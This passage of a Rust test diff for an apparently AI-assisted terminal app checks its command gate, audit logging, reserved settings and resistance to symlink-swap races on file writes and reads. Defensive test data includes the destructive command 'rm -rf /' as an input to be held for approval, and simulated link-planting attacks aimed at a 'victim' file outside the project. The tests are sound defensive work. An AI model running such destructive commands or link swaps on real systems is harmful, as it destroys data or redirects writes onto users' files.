+                    || 7,
+                );
+                assert_eq!(payload["run"], serde_json::json!([]));
+                assert!(payload["match"].is_null());
             }
 
             #[test]
@@ -11610,13 +19300,14 @@ mod tests {
                     }]);
                 let payload = trigger_fired_payload(
                     &compile(std::slice::from_ref(&mine)),
-                    Consent::Unasked,
+                    TriggerConsent::Unasked,
                     &PaneId::from_external("pane-1".to_string()),
                     None,
-                    &mine.id,
-                    &mine.name,
+                    &mine,
+                    None,
                     None,
                     "error: no",
+                    || 7,
                 );
                 assert_eq!(payload["run"], serde_json::json!(["cargo check"]));
                 assert!(payload["withheld"].is_null());
@@ -11692,10 +19383,7 @@ mod tests {
         ///
         /// The store is in memory rather than on disk because nothing here reads it
         /// twice, and an audit row is written and read within one test.
-        /// `pub(super)` because `zellij_gate` below asks the same question of the same
-        /// wiring. Two spellings of "the engine as the app seeds it" is how one module
-        /// ends up asserting against a rule set the product does not ship.
-        pub(super) fn gate() -> (
+        fn gate() -> (
             RulesEngine,
             block_engine::Store,
             crate::origin::PendingOrigins,
@@ -11711,10 +19399,131 @@ mod tests {
             )
         }
 
-        pub(super) fn aliases() -> ShellAliases {
+        fn aliases() -> ShellAliases {
             ShellAliases {
                 enumerated: true,
                 ..Default::default()
+            }
+        }
+
+        #[test]
+        fn a_request_is_recorded_before_anything_can_answer_it() {
+            // #502: a held request can be answered at once, and its answer's row must come
+            // after this one. The database is kept busy, so a row not yet written shows.
+            let dir = tempfile::tempdir().unwrap();
+            let path = dir.path().join("workspace.sqlite3");
+            let store = block_engine::Store::open(&path).unwrap();
+            let (rules, _, origins) = gate();
+            let other = rusqlite::Connection::open(&path).unwrap();
+            other.execute_batch("BEGIN IMMEDIATE").unwrap();
+            std::thread::scope(|s| {
+                let asked = s.spawn(|| {
+                    evaluate_action(
+                        &rules,
+                        &store,
+                        &origins,
+                        &aliases(),
+                        "rm -rf /",
+                        "/Users/dev/proj",
+                        Asker::Trigger("Rust error"),
+                        rules_engine::Ground::default(),
+                    )
+                });
+                std::thread::sleep(std::time::Duration::from_millis(300));
+                let held = rules.pending_count();
+                other.execute_batch("COMMIT").unwrap();
+                assert_eq!(held, 0, "held before its requested row was written");
+                assert!(matches!(
+                    asked.join().unwrap().decision,
+                    Decision::RequireApproval { .. }
+                ));
+            });
+            let audit = store.recent_audit(10).unwrap();
+            assert!(audit.iter().any(|r| r.phase == "requested"));
+        }
+
+        #[test]
+        fn a_trigger_s_push_the_scan_refuses_is_denied_with_the_scan_as_authority_and_nothing_held()
+        {
+            // Spec 026 FR-002: `evaluate_action` is the scan's second caller.
+            let dir = tempfile::tempdir().unwrap();
+            let (script, ran) = (dir.path().join("guard"), dir.path().join("ran"));
+            std::fs::write(
+                &script,
+                format!(
+                    "cat > '{}'\nprintf '%s\\n' '{}'\n",
+                    ran.display(),
+                    r#"{"hookSpecificOutput":{"permissionDecision":"deny","permissionDecisionReason":"stand-in found ███"}}"#
+                ),
+            )
+            .unwrap();
+            let guard = || {
+                Some(crate::publish_guard::Guard {
+                    node: "/bin/sh".into(),
+                    script: script.clone(),
+                    env: Vec::new(),
+                })
+            };
+            let (rules, store, origins) = gate();
+            let at = |host, line| {
+                evaluate_action_on(
+                    host,
+                    &rules,
+                    &store,
+                    &origins,
+                    &aliases(),
+                    line,
+                    "/Users/dev/proj",
+                    Asker::Trigger("Release"),
+                    rules_engine::Ground::default(),
+                    &guard,
+                )
+            };
+            // On another host the repository the line pushes is not here to read.
+            let elsewhere = at("devbox", "git push origin main");
+            assert!(matches!(
+                elsewhere.decision,
+                Decision::RequireApproval { .. }
+            ));
+            assert!(!ran.exists());
+            assert_eq!(rules.pending_count(), 1);
+
+            let result = at(LOCAL_HOST, "git push origin main");
+            match &result.decision {
+                Decision::Deny { reason, .. } => assert_eq!(reason, "stand-in found ███"),
+                other => panic!("{other:?}"),
+            }
+            assert_eq!(rules.pending_count(), 1, "nothing more is held");
+            assert_eq!(result.origin, None);
+            let audit = store.recent_audit(10).unwrap();
+            let denied = audit
+                .iter()
+                .find(|r| r.decision.as_deref() == Some("denied"))
+                .expect("the refusal is recorded");
+            assert_eq!(denied.authority.as_deref(), Some("publish-guard"));
+        }
+
+        #[test]
+        fn a_trigger_or_step_allow_tervin_could_not_record_is_refused() {
+            // #587: Tervin sends these itself, so not unrecorded.
+            let (rules, _, origins) = gate();
+            let (store, _dir) = crate::recorder::will_not_record();
+            for asker in [Asker::Trigger("Rust error"), Asker::Step] {
+                let result = evaluate_action(
+                    &rules,
+                    &store,
+                    &origins,
+                    &aliases(),
+                    "ls",
+                    "/Users/dev/proj",
+                    asker,
+                    rules_engine::Ground::default(),
+                );
+                match &result.decision {
+                    Decision::Deny { reason, .. } => assert!(reason.contains("audit log")),
+                    other => panic!("an unrecorded allow went ahead: {other:?}"),
+                }
+                assert_eq!(result.origin, None);
             }
         }
 
@@ -11779,17 +19588,60 @@ mod tests {
             block
         }
 
-        /// The write `lib/steprunner.ts` makes after the gate has allowed a step, byte for
-        /// byte: the line it was given and the one carriage return in the product. This is
-        /// the half `evaluate_action` cannot do and must not assume — see
-        /// [`crate::origin`], and `a_trigger_the_rules_allowed_and_nobody_submitted_names_nothing`
-        /// below for what happens when it does not arrive.
+        /// The write `lib/steprunner.ts` makes after the gate has allowed a step. This is
+        /// the half `evaluate_action` cannot do and must not assume, see [`crate::origin`],
+        /// and `a_trigger_the_rules_allowed_and_nobody_submitted_names_nothing` below for
+        /// what happens when it does not arrive.
         fn submitted(
             origins: &crate::origin::PendingOrigins,
             pane: &tervin_core::PaneId,
-            command: &str,
+            allowed: &EvaluationResult,
         ) {
-            origins.written_to_a_pane(pane.as_str(), format!("{command}\r").as_bytes());
+            let origin = allowed.origin.expect("the gate recorded no dispatch");
+            origins.written_to_a_pane(pane.as_str(), origin);
+        }
+
+        #[test]
+        fn blocks_claimed_in_the_order_they_finished_keep_their_own_dispatch_however_they_are_written(
+        ) {
+            // #306, item 2: two triggers send one line to one pane; each Block's row was
+            // written by a worker of its own, and the second's could claim the first's
+            // dispatch. The claim is taken as each Block finishes, so write order is free.
+            let (rules, store, origins) = gate();
+            let pane = tervin_core::PaneId::new();
+            for name in ["First", "Second"] {
+                let allowed = evaluate_action(
+                    &rules,
+                    &store,
+                    &origins,
+                    &aliases(),
+                    "cargo fmt",
+                    "/Users/dev/proj",
+                    Asker::Trigger(name),
+                    rules_engine::Ground::default(),
+                );
+                submitted(&origins, &pane, &allowed);
+            }
+            let first = ran(&pane, "cargo fmt", "/Users/dev/proj");
+            let second = ran(&pane, "cargo fmt", "/Users/dev/proj");
+            let (one, two) = (origins.claim(&first), origins.claim(&second));
+            crate::ledger::record_claimed_block(&store, two, &second).unwrap();
+            crate::ledger::record_claimed_block(&store, one, &first).unwrap();
+            let named = |block: &block_engine::Block| {
+                store
+                    .recent_runs(2)
+                    .unwrap()
+                    .into_iter()
+                    .find(|r| r.run.block_id.as_ref() == Some(&block.id))
+                    .map(|r| r.run.actor)
+            };
+            let trigger = |name: &str| {
+                Some(block_engine::run::Actor::Trigger {
+                    name: name.to_string(),
+                })
+            };
+            assert_eq!(named(&first), trigger("First"));
+            assert_eq!(named(&second), trigger("Second"));
         }
 
         #[test]
@@ -11817,7 +19669,7 @@ mod tests {
             );
 
             let pane = tervin_core::PaneId::new();
-            submitted(&origins, &pane, "cargo fmt");
+            submitted(&origins, &pane, &result);
             crate::ledger::record_block(
                 &store,
                 &origins,
@@ -11842,8 +19694,8 @@ mod tests {
             // set. Tervin held this command, an enforceable rule allowed it, and both
             // halves went into the audit table — and the Run said `ungated`, which reads
             // as *no rule asked about this* beside a command a rule had just answered. The
-            // decision was three columns away the whole time: `gate_for` keys on a Thread
-            // and a trigger has none, so nothing could ask for it.
+            // decision was three columns away the whole time, written with `thread_id` NULL
+            // where nothing could ask for it.
             let (rules, store, origins) = gate();
             let result = evaluate_action(
                 &rules,
@@ -11862,7 +19714,7 @@ mod tests {
             );
 
             let pane = tervin_core::PaneId::new();
-            submitted(&origins, &pane, "cargo fmt");
+            submitted(&origins, &pane, &result);
             crate::ledger::record_block(
                 &store,
                 &origins,
@@ -11919,7 +19771,7 @@ mod tests {
             );
 
             let pane = tervin_core::PaneId::new();
-            submitted(&origins, &pane, "cargo fmt");
+            submitted(&origins, &pane, &result);
             crate::ledger::record_block(
                 &store,
                 &origins,
@@ -12050,7 +19902,7 @@ mod tests {
             // trigger's own row, arriving second, said `human`. Two rows wrong, and the
             // one that mattered was the person's.
             let (rules, store, origins) = gate();
-            evaluate_action(
+            let result = evaluate_action(
                 &rules,
                 &store,
                 &origins,
@@ -12062,7 +19914,7 @@ mod tests {
             );
 
             let (theirs, mine) = (tervin_core::PaneId::new(), tervin_core::PaneId::new());
-            submitted(&origins, &theirs, "cargo fmt");
+            submitted(&origins, &theirs, &result);
             for pane in [&mine, &theirs] {
                 crate::ledger::record_block(
                     &store,
@@ -12094,7 +19946,7 @@ mod tests {
             // watched a trigger run is the ordinary thing to do, and a queue that answered
             // twice would file their command under the trigger's name.
             let (rules, store, origins) = gate();
-            evaluate_action(
+            let result = evaluate_action(
                 &rules,
                 &store,
                 &origins,
@@ -12106,7 +19958,7 @@ mod tests {
             );
 
             let pane = tervin_core::PaneId::new();
-            submitted(&origins, &pane, "cargo fmt");
+            submitted(&origins, &pane, &result);
             for _ in 0..2 {
                 crate::ledger::record_block(
                     &store,
@@ -12156,7 +20008,7 @@ mod tests {
             rule.reason = "Deploys are not run unattended.".to_string();
             rules.add_rule(rule);
 
-            evaluate_action(
+            let result = evaluate_action(
                 &rules,
                 &store,
                 &origins,
@@ -12167,11 +20019,10 @@ mod tests {
                 rules_engine::Ground::default(),
             );
 
-            // The write is made anyway, which is the stronger form of the claim: a denial
-            // leaves nothing behind for one to promote, so even the bytes going out — a
-            // person running the refused command by hand — names nobody.
+            // A denial leaves nothing behind for a write to promote, so a person running the
+            // refused command by hand names nobody.
+            assert_eq!(result.origin, None);
             let pane = tervin_core::PaneId::new();
-            submitted(&origins, &pane, "deploy.sh prod");
             crate::ledger::record_block(
                 &store,
                 &origins,
@@ -12385,120 +20236,6 @@ mod tests {
         }
     }
 
-    /// What the gate in front of a zellij row is actually worth on the shipped rule set.
-    ///
-    /// Two claims, and they are here rather than in a comment because a comment saying
-    /// "no audit row is written for these" is exactly the kind of sentence that was
-    /// wrong for a release and read as true the whole time. `session_manager` renders
-    /// the line and `rules-engine` judges it; neither crate can see the other, and this
-    /// is the only place both are on the table at once.
-    mod zellij_gate {
-        use super::trigger_audit::{aliases, gate};
-        use super::*;
-        use session_manager::zellij::Verb;
-
-        /// The session every line here is aimed at.
-        const SESSION: &str = "work";
-
-        fn line(verb: &Verb) -> String {
-            session_manager::zellij::command_line(SESSION, verb)
-        }
-
-        #[test]
-        fn an_allowed_zellij_verb_leaves_nothing_behind_in_the_audit() {
-            let (rules, store, origins) = gate();
-            let result = evaluate_action(
-                &rules,
-                &store,
-                &origins,
-                &aliases(),
-                &line(&Verb::NewTab { name: None }),
-                "/Users/dev/proj",
-                // A person pressed a palette row, and that is the whole reason there is
-                // no record: `evaluate_action` writes its two rows for a command Tervin
-                // will submit into a pane, and this allow ends in an argv on a zellij
-                // socket — no Block, no ledger Run, nothing for a decision to be read
-                // back beside.
-                Asker::Person,
-                // A test standing nowhere in particular: no worktree, no project and no
-                // home, so every path in these commands places as elsewhere. None of these
-                // cases is about where a path landed.
-                rules_engine::Ground::default(),
-            );
-
-            assert!(
-                matches!(result.decision, Decision::Allow { .. }),
-                "a plain `zellij action` line was not allowed: {:?}",
-                result.decision
-            );
-            assert!(
-                store
-                    .recent_audit(10)
-                    .expect("reading the audit")
-                    .is_empty(),
-                "an allowed zellij row left an audit row; the interface says it does not"
-            );
-        }
-
-        #[test]
-        fn a_tab_name_can_raise_the_sheet_under_the_rules_that_ship() {
-            let (rules, store, origins) = gate();
-            // Nobody wrote a policy rule to make this happen, and nothing in the
-            // interface can: the shipped "Force push" rule is an unanchored regex over
-            // the whole line, and a tab name is part of that line. So the approval sheet
-            // *is* reachable by hand — type this name into the palette's rename box —
-            // and the documentation that said it was not was describing a product with a
-            // different rule set.
-            let verb = Verb::RenameTab {
-                name: "git push --force".to_string(),
-            };
-            let result = evaluate_action(
-                &rules,
-                &store,
-                &origins,
-                &aliases(),
-                &line(&verb),
-                "/Users/dev/proj",
-                Asker::Person,
-                // A test standing nowhere in particular: no worktree, no project and no
-                // home, so every path in these commands places as elsewhere. None of these
-                // cases is about where a path landed.
-                rules_engine::Ground::default(),
-            );
-
-            let request = match &result.decision {
-                Decision::RequireApproval { request } => request,
-                other => {
-                    panic!("a tab name carrying a shipped rule's pattern was not held: {other:?}")
-                }
-            };
-            assert_eq!(request.action, line(&verb));
-            // The half a person actually reads, and the reason this test is not only
-            // about reachability. `PolicyEngine::evaluate` step 2 forces the prompt from
-            // the rule and takes the sentence from the rule, while `risk` stays the
-            // classifier's own — so the sheet draws a **low** risk chip over a sentence
-            // about overwriting history on a remote, for a rename that runs over a local
-            // socket and pushes nothing. Both halves are pinned, because the mismatch is
-            // the thing worth knowing and either one alone reads as ordinary.
-            assert_eq!(request.reason, "Overwrites history on the remote.");
-            assert_eq!(request.risk.level, tervin_core::RiskLevel::Low);
-            assert!(request.risk.reasons.is_empty());
-            // Not a bug in the quoting, and not one to fix in the classifier either:
-            // patterns are matched against the whole line on purpose, because
-            // `sh -c 'git push --force'` has to be caught and it is the same shape.
-            // Over-matching fails towards asking, and `runZellijVerb` sends nothing
-            // until the answer is yes.
-            // Held is not decided. `evaluate_action` deliberately records nothing for a
-            // request nobody has answered yet; the row for this line is written by
-            // `resolve_request` when somebody presses a button, which is asserted in
-            // `tests/approval_decision_path.rs`.
-            assert!(store
-                .recent_audit(10)
-                .expect("reading the audit")
-                .is_empty());
-        }
-    }
-
     #[test]
     fn the_help_parsing_setting_is_off_until_it_is_stored() {
         // Against a real store rather than a map: the claim is about what a fresh
@@ -12537,6 +20274,118 @@ mod tests {
             HelpParsing::from_setting(store.kv_get(HELP_PARSING_KEY).unwrap().as_deref()),
             HelpParsing::Off,
         );
+    }
+
+    /// Every key another writer owns, by that writer's own constant (#261).
+    fn keys_another_command_owns() -> Vec<String> {
+        let root = std::path::Path::new("/tmp/a-project");
+        vec![
+            crate::state::consent_key(root),
+            format!("{}2f746d70", crate::state::WORKSPACE_CONSENT_BYTES_PREFIX),
+            format!("{}an-id", crate::state::USER_RULE_PREFIX),
+            format!("{}built_in.sudo", crate::state::RULE_SWITCH_PREFIX),
+            crate::state::CTL_KEY.to_string(),
+            crate::state::TRIGGERS_KEY.to_string(),
+            crate::state::RETENTION_KEY.to_string(),
+            crate::hotkey::HOTKEY_KEY.to_string(),
+            crate::hotkey::QUICK_HOTKEY_KEY.to_string(),
+            crate::state::NOTIFICATIONS_KEY.to_string(),
+            crate::macos::keep_awake::SETTING.to_string(),
+            crate::connection_profiles::STORE_KEY.to_string(),
+            crate::state::LAST_PROJECT_KEY.to_string(),
+            crate::mcp_server::SEEN_KEY.to_string(),
+        ]
+    }
+
+    #[test]
+    fn settings_set_cannot_record_consent_the_consent_command_did_not_check() {
+        // #261's own input: the record `workspace_dir_consent` writes only after comparing
+        // the listing's digest with the directory as it is now, written with no comparison.
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let root = tempfile::tempdir().expect("a scratch directory");
+        let digest = block_engine::workspace_dir::discover(root.path()).digest;
+        let record = serde_json::json!({ "digest": digest, "at": "2026-11-19T00:00:00Z" });
+
+        let refused = write_setting(
+            &store,
+            &crate::state::consent_key(root.path()),
+            &record.to_string(),
+        )
+        .expect_err("settings_set wrote a consent record");
+
+        assert_eq!(refused.code, "reserved_setting");
+        assert!(
+            refused.message.contains("workspace_dir_consent"),
+            "{}",
+            refused.message
+        );
+        assert_eq!(
+            crate::state::read_consent(&store, root.path(), &digest),
+            crate::state::Consent::Unasked,
+        );
+    }
+
+    #[test]
+    fn settings_set_refuses_every_key_another_command_owns() {
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        for key in keys_another_command_owns() {
+            let refused =
+                write_setting(&store, &key, "on").expect_err(&format!("settings_set wrote {key}"));
+            assert_eq!(refused.code, "reserved_setting", "{key}");
+            assert!(
+                refused.message.contains("Nothing was changed"),
+                "{key}: {}",
+                refused.message
+            );
+            assert_eq!(store.kv_get(&key).expect("reading it back"), None, "{key}");
+        }
+    }
+
+    #[test]
+    fn settings_set_refuses_the_scf_connection_and_its_follow_markers() {
+        // Spec 042: a URL written here would skip the HTTPS check `scf_settings_save` makes.
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        let url = r#"{"url":"http://scf.example.com"}"#;
+        let marker = format!("{}following.thr_1", crate::scf::KEY_PREFIX);
+        for setting in [crate::scf::CONNECTION_KEY, marker.as_str()] {
+            let refused = write_setting(&store, setting, url).expect_err(setting);
+            assert_eq!(refused.code, "reserved_setting", "{setting}");
+        }
+    }
+
+    #[test]
+    fn settings_set_still_writes_the_keys_the_window_writes() {
+        // The keys `settingsSet(` names under `ui/src` on 2026-11-20. The Touch ID switch,
+        // the clipboard grants and the disclosure preferences among them: each is read and
+        // decided by the window or is a preference, so nothing outside it trusts the row
+        // as a record of a check.
+        let store = block_engine::Store::open_in_memory().expect("an in-memory store");
+        for key in [
+            "appearance",
+            "customThemes",
+            "keybindings",
+            "keybindings.custom",
+            "disclosureLevel",
+            "inspectorOpen",
+            "railExpanded",
+            "listColumnWidth",
+            "mcp.server_enabled",
+            HELP_PARSING_KEY,
+            crate::macos::touch_id::SETTING_KEY,
+            "plan.view.thread_1",
+            "terminalThreadsOpen",
+            "terminalDockOpen",
+            "workflowRuns",
+            "clipboardAllowedHosts",
+            "disclosure.prompt_text",
+        ] {
+            write_setting(&store, key, "true").unwrap_or_else(|e| panic!("{key}: {e:?}"));
+            assert_eq!(
+                store.kv_get(key).expect("reading it back").as_deref(),
+                Some("true"),
+                "{key}"
+            );
+        }
     }
 
     #[test]
@@ -13288,6 +21137,1081 @@ mod tests {
         assert_eq!(std::fs::read_to_string(&target).unwrap(), "TOKEN=1\n");
     }
 
+    /// The names in a directory, for "nothing was created here".
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    fn names_in(dir: &Path) -> Vec<std::ffi::OsString> {
+        let mut names: Vec<_> = std::fs::read_dir(dir)
+            .unwrap()
+            .map(|entry| entry.unwrap().file_name())
+            .collect();
+        names.sort();
+        names
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_parent_swapped_for_a_link_after_the_check_does_not_move_the_write_outside() {
+        // The sequence a check by path cannot see: `src` is where it should be when it
+        // is looked at, and is a link to somewhere else by the time anything is created.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let src = project.join("src");
+        std::fs::create_dir_all(&src).unwrap();
+        let target = src.join("main.rs");
+        std::fs::write(&target, "fn main() {}\n").unwrap();
+        std::fs::write(outside.join("main.rs"), "theirs\n").unwrap();
+
+        let refused = replace_beside_after(
+            &target,
+            "fn main() { todo!() }\n",
+            None,
+            None,
+            &|dir, _| inside_project(dir, &project, NO_WORKTREES),
+            |_| {
+                std::fs::rename(&src, project.join("src.old")).unwrap();
+                std::os::unix::fs::symlink(&outside, &src).unwrap();
+            },
+        );
+
+        assert_eq!(
+            names_in(&outside),
+            ["main.rs"],
+            "something was created outside the project"
+        );
+        assert_eq!(
+            std::fs::read_to_string(outside.join("main.rs")).unwrap(),
+            "theirs\n",
+            "a file outside the project was replaced"
+        );
+        let refused = refused.expect_err("a write through a swapped parent was reported done");
+        assert!(
+            refused.message.contains("Nothing was written"),
+            "{refused:?}"
+        );
+        assert_eq!(
+            std::fs::read_to_string(project.join("src.old/main.rs")).unwrap(),
+            "fn main() {}\n"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn an_ancestor_swapped_for_a_link_after_the_check_does_not_move_the_write_outside() {
+        // One level up, where refusing to follow a link at the last name does nothing:
+        // `app/src` is a real directory both before and after, and a different one.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let app = project.join("app");
+        std::fs::create_dir_all(app.join("src")).unwrap();
+        std::fs::create_dir_all(outside.join("src")).unwrap();
+        let target = app.join("src/main.rs");
+        std::fs::write(&target, "fn main() {}\n").unwrap();
+
+        let refused = replace_beside_after(
+            &target,
+            "fn main() { todo!() }\n",
+            None,
+            None,
+            &|dir, _| inside_project(dir, &project, NO_WORKTREES),
+            |_| {
+                std::fs::rename(&app, project.join("app.old")).unwrap();
+                std::os::unix::fs::symlink(&outside, &app).unwrap();
+            },
+        );
+
+        assert!(
+            names_in(&outside.join("src")).is_empty(),
+            "something was created outside the project"
+        );
+        let refused = refused.expect_err("a write through a swapped ancestor was reported done");
+        assert!(
+            refused
+                .message
+                .contains(&outside.join("src").display().to_string()),
+            "the refusal does not say where the directory now is: {refused:?}"
+        );
+        assert_eq!(
+            std::fs::read_to_string(project.join("app.old/src/main.rs")).unwrap(),
+            "fn main() {}\n"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_notebooks_directory_swapped_for_a_link_after_the_check_is_not_written_through() {
+        // The notebook's own rule, asked a second time of the directory the write holds.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        std::fs::create_dir_all(tervin.join("notebooks")).unwrap();
+        std::fs::create_dir_all(outside.join("notebooks")).unwrap();
+        let target = tervin_directory_inside(
+            &project,
+            &tervin.join("notebooks/setup.md"),
+            "notebooks/setup.md",
+            NOTEBOOK_SAVE,
+        )
+        .unwrap();
+
+        let refused = replace_beside_after(
+            &target,
+            "# Setup\n",
+            None,
+            None,
+            &|dir, _| inside_tervin(&project, dir),
+            |_| {
+                std::fs::rename(&tervin, project.join(".tervin.old")).unwrap();
+                std::os::unix::fs::symlink(&outside, &tervin).unwrap();
+            },
+        );
+
+        assert!(
+            names_in(&outside.join("notebooks")).is_empty(),
+            "a notebook was written outside the project"
+        );
+        refused.expect_err("a notebook written through a swapped .tervin was reported saved");
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_temporary_file_that_is_already_a_planted_link_is_refused_rather_than_written_through() {
+        // **The guarantee, not the convenience.** The temporary name carries a fresh uuid,
+        // so no repository can commit a link at it; that holds only while the name stays
+        // unguessable. The exclusive, no-follow create is what holds whatever chose the
+        // name, and the only way to exercise it is a link at the exact name this save is
+        // about to create, which is what the seam hands over. A link at any other name
+        // passes whether or not the create is exclusive. Moved here from
+        // `tests/spec_paths_and_identity.rs` with the Spec save's own `replace_file`.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let specs = project.join(".tervin/specs");
+        std::fs::create_dir_all(&specs).unwrap();
+        let victim = outside.join("victim.txt");
+        std::fs::write(&victim, "the user's own file").unwrap();
+        let destination = specs.join("demo.md");
+
+        let refused = replace_beside_after(
+            &destination,
+            "SPEC TEXT WRITTEN BY TERVIN",
+            None,
+            None,
+            &|dir, _| inside_tervin(&project, dir),
+            |temp| std::os::unix::fs::symlink(&victim, temp).unwrap(),
+        );
+
+        refused.expect_err("a temporary name that was already a planted link was written through");
+        assert_eq!(
+            std::fs::read_to_string(&victim).unwrap(),
+            "the user's own file",
+            "the write followed a link at the temporary name it chose"
+        );
+        assert!(
+            std::fs::symlink_metadata(&destination).is_err(),
+            "the refused write still produced a spec file"
+        );
+    }
+
+    /// A plan authorised in `<project>/plans`, a file of the same name somewhere else,
+    /// and the root the authorisation chose.
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    fn authorised_plan_and_a_decoy(project: &Path, outside: &Path) -> (PathBuf, PathBuf, PathBuf) {
+        let plans = project.join("plans");
+        std::fs::create_dir_all(&plans).unwrap();
+        let plan = plans.join("proposal.md");
+        std::fs::write(&plan, "# Ours\n").unwrap();
+        let decoy = outside.join("proposal.md");
+        std::fs::write(&decoy, "private\n").unwrap();
+        let (target, root) =
+            authorised_plan(&plan.display().to_string(), project, &[], &[]).unwrap();
+        assert_eq!(
+            read_inside_after(&target, &|d| d.starts_with(&root), || {}).unwrap(),
+            "# Ours\n"
+        );
+        (plans, target, root)
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_plans_directory_swapped_for_a_link_after_authorisation_is_not_read_through() {
+        // Round 3's W2, first half: `plans` is renamed away and a link to somewhere
+        // private left in its place once the plan has been authorised.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let (plans, target, root) = authorised_plan_and_a_decoy(&project, &outside);
+
+        let read = read_inside_after(&target, &|dir| dir.starts_with(&root), || {
+            std::fs::rename(&plans, project.join("plans.old")).unwrap();
+            std::os::unix::fs::symlink(&outside, &plans).unwrap();
+        });
+
+        assert!(
+            read.is_err(),
+            "a file outside the project was read into the plan view: {read:?}"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_plan_file_swapped_for_a_link_after_authorisation_is_not_read_through() {
+        // W2's second half: the directory stays and the file itself becomes a link.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let (_plans, target, root) = authorised_plan_and_a_decoy(&project, &outside);
+
+        let read = read_inside_after(&target, &|dir| dir.starts_with(&root), || {
+            std::fs::remove_file(&target).unwrap();
+            std::os::unix::fs::symlink(outside.join("proposal.md"), &target).unwrap();
+        });
+
+        assert!(
+            read.is_err(),
+            "a file outside the project was read into the plan view: {read:?}"
+        );
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_tervin_directory_moved_out_while_notebook_directories_are_made_keeps_none_of_them() {
+        // Round 3's W3: `.tervin` is held and checked, then renamed out of the project
+        // before `new/sub` is made below it. Once with `notebooks` already there and once
+        // with the walk making it too.
+        for notebooks_existed in [true, false] {
+            let project_dir = tempfile::tempdir().unwrap();
+            let sibling_dir = tempfile::tempdir().unwrap();
+            let project = scratch(&project_dir);
+            let outside = scratch(&sibling_dir);
+            let tervin = project.join(".tervin");
+            std::fs::create_dir_all(&tervin).unwrap();
+            if notebooks_existed {
+                std::fs::create_dir(tervin.join("notebooks")).unwrap();
+            }
+            let moved = outside.join("moved");
+
+            let refused = tervin_directory_inside_after(
+                &project,
+                &tervin.join("notebooks/new/sub/plan.md"),
+                "notebooks/new/sub/plan.md",
+                NOTEBOOK_SAVE,
+                |moment| {
+                    if let WalkMoment::TervinHeld = moment {
+                        std::fs::rename(&tervin, &moved).unwrap();
+                    }
+                },
+            );
+
+            let left: Vec<_> = if notebooks_existed {
+                names_in(&moved.join("notebooks"))
+            } else {
+                names_in(&moved)
+            };
+            assert!(
+                left.is_empty(),
+                "notebooks existed {notebooks_existed}: directories were left outside the project: {left:?}"
+            );
+            let refused =
+                refused.expect_err("a notebook directory outside the project was accepted");
+            assert!(
+                refused.message.contains(&moved.display().to_string()),
+                "the refusal does not say where .tervin went: {refused:?}"
+            );
+            assert!(
+                refused.message.contains("Nothing was written"),
+                "{refused:?}"
+            );
+        }
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_directory_made_and_then_swapped_for_a_link_is_still_accounted_for() {
+        // Round 4's first W3 sequence: `.tervin` moves out after it is asked, `mkdirat`
+        // makes `notebooks` there, and before it is opened that directory is renamed to
+        // `notebooks.saved` and a link put at its name, so the open is what fails.
+        let project_dir = tempfile::tempdir().unwrap();
+        let sibling_dir = tempfile::tempdir().unwrap();
+        let project = scratch(&project_dir);
+        let outside = scratch(&sibling_dir);
+        let tervin = project.join(".tervin");
+        std::fs::create_dir_all(&tervin).unwrap();
+        let moved = outside.join("moved");
+
+        let refused = tervin_directory_inside_after(
+            &project,
+            &tervin.join("notebooks/new/plan.md"),
+            "notebooks/new/plan.md",
+            NOTEBOOK_SAVE,
+            |moment| match moment {
+                WalkMoment::TervinHeld => std::fs::rename(&tervin, &moved).unwrap(),
+                WalkMoment::Made => {
+                    let made = moved.join("notebooks");
+                    std::fs::rename(&made, moved.join("notebooks.saved")).unwrap();
+                    std::os::unix::fs::symlink(&outside, &made).unwrap();
+                }
+                _ => {}
+            },
+        );
+
+        let refused = refused.expect_err("a walk that could not open what it made was accepted");
+        assert!(
+            refused.message.contains(&moved.display().to_string()),
+            "the refusal does not say where .tervin went: {refused:?}"
+        );
+        // The directory it made is out of reach by name now, and the refusal says so
+        // rather than that nothing was made.
+        assert!(
+            !refused.message.contains("had made no directories"),
+            "a directory Tervin made was forgotten: {refused:?}"
+        );
+        assert!(
+            refused
+                .message
+                .contains("left these directories it had made")
+                && refused.message.contains("notebooks (that name now holds"),
+            "the directory left outside is not reported: {refused:?}"
+        );
+        // The link at that name is not a directory and was not Tervin's to remove.
+        assert!(moved.join("notebooks").is_symlink());
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn a_directory_made_that_cannot_be_opened_is_removed_once_it_is_outside() {
+        // The same failure after `mkdirat` with nothing swapped: the directory is there
